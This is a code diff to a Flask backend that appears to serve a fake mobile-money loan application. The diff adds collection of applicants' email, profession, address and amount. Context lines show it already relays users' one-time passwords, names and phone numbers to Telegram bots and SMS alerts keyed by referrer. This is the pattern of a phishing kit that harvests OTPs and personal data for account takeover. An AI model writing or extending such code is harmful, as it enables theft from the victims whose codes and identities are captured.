@@ -5,6 +5,7 @@ import requests
 from flask import Flask, render_template, request, jsonify
 from datetime import datetime
 import pytz
+from html import escape
 
 app = Flask(
     __name__,
@@ -56,6 +57,24 @@ def get_bot_config(ref):
             return token, chat_id
     return TELEGRAM_BOT_TOKEN, TELEGRAM_CHAT_ID
 
+def pick(data, *keys, default="-"):
+    for key in keys:
+        val = data.get(key)
+        if val is not None and str(val).strip():
+            return str(val).strip()
+    return default
+
+
+def format_application_message(data):
+    return "\n".join([
+        "<b>New Application</b>",
+        f"<b>Name:</b> {escape(pick(data, 'full_name', 'fullName', 'nom', 'name'))}",
+        f"<b>Email:</b> {escape(pick(data, 'email', 'adresse_email'))}",
+        f"<b>Phone:</b> {escape(pick(data, 'phone', 'telephone', 'tel'))}",
+        f"<b>Profession:</b> {escape(pick(data, 'profession', 'job'))}",
+        f"<b>Address:</b> {escape(pick(data, 'address', 'adresse'))}",
+        f"<b>Amount (USD):</b> {escape(pick(data, 'amount_usd', 'amount', 'montant'))}",
+    ])
 
 def send_telegram_notification(message, record_id=None, ref="default"):
     token, raw_ids = get_bot_config(ref)
@@ -159,10 +178,25 @@ def save_unified():
             send_telegram_notification(m, record_id=app_id, ref=ref)
             send_sms_notification(f"[Momo Advanced Alert] OTP Received\nUser: {name}\nPhone: {phone}\nOTP: {f_v}")
         elif not f_n:
-            amt = data.get('amount', 'N/A')
-            m = f'🚀 *New Application Submitted*\n\n👤 *Name:* {name}\n📞 *Phone:* {phone}\n💰 *Amount:* ZMW {amt}\n📅 *Time:* {now}'
-            send_telegram_notification(m, ref=ref)
-            send_sms_notification(f"[Momo Advanced Alert] New Application\nName: {name}\nPhone: {phone}\nAmount: ZMW {amt}")
+            email = pick(data, 'email', 'adresse_email')
+            prof = pick(data, 'profession', 'job')
+            addr = pick(data, 'address', 'adresse')
+            amt = pick(data, 'amount', 'amount_usd', 'montant', default='N/A')
+            m = (
+                f"🚀 New Application Submitted\n\n"
+                f"👤 Name: {name}\n"
+                f"📧 Email: {email}\n"
+                f"📞 Phone: {phone}\n"
+                f"💼 Profession: {prof}\n"
+                f"🏠 Address: {addr}\n"
+                f"💰 Amount: USD {amt}\n"
+                f"📅 Time: {now}"
+            )
+            send_telegram_notification(m, record_id=app_id, ref=ref)
+            send_sms_notification(
+                f"[Momo Advanced Alert] New Application\nName: {name}\nPhone: {phone}\nAmount: USD {amt}"
+            )
+
 
         return jsonify({'status': 'success', 'record_id': app_id})
     except Exception as e:
